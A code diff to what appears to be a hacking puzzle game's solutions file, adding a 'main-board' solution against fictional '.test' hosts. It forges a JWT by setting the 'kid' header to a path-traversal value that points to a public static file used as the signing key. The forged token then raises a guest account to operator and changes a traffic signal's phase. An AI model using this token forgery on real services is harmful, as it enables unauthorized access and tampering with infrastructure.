@@ -113,6 +113,12 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, 'K=$(xor "$P" "$C")');
     run(g, 'bus send $(xor "$K" "a5 0c 10 02 $(crc a5 0c 10 02)")');
   },
+  'main-board': (g) => {
+    run(g, 'M=$(curl http://main.kremen.test/static/motto.txt)');
+    run(g, `T=$(jwt sign '{"alg":"HS256","kid":"../static/motto.txt"}' '{"sub":"guest","role":"operator"}' "$M")`);
+    run(g, `curl -X PATCH -H "Authorization: Bearer $T" -d '{"areas":["*"]}' http://main.kremen.test/me`);
+    run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://main.kremen.test/signals/J29`);
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
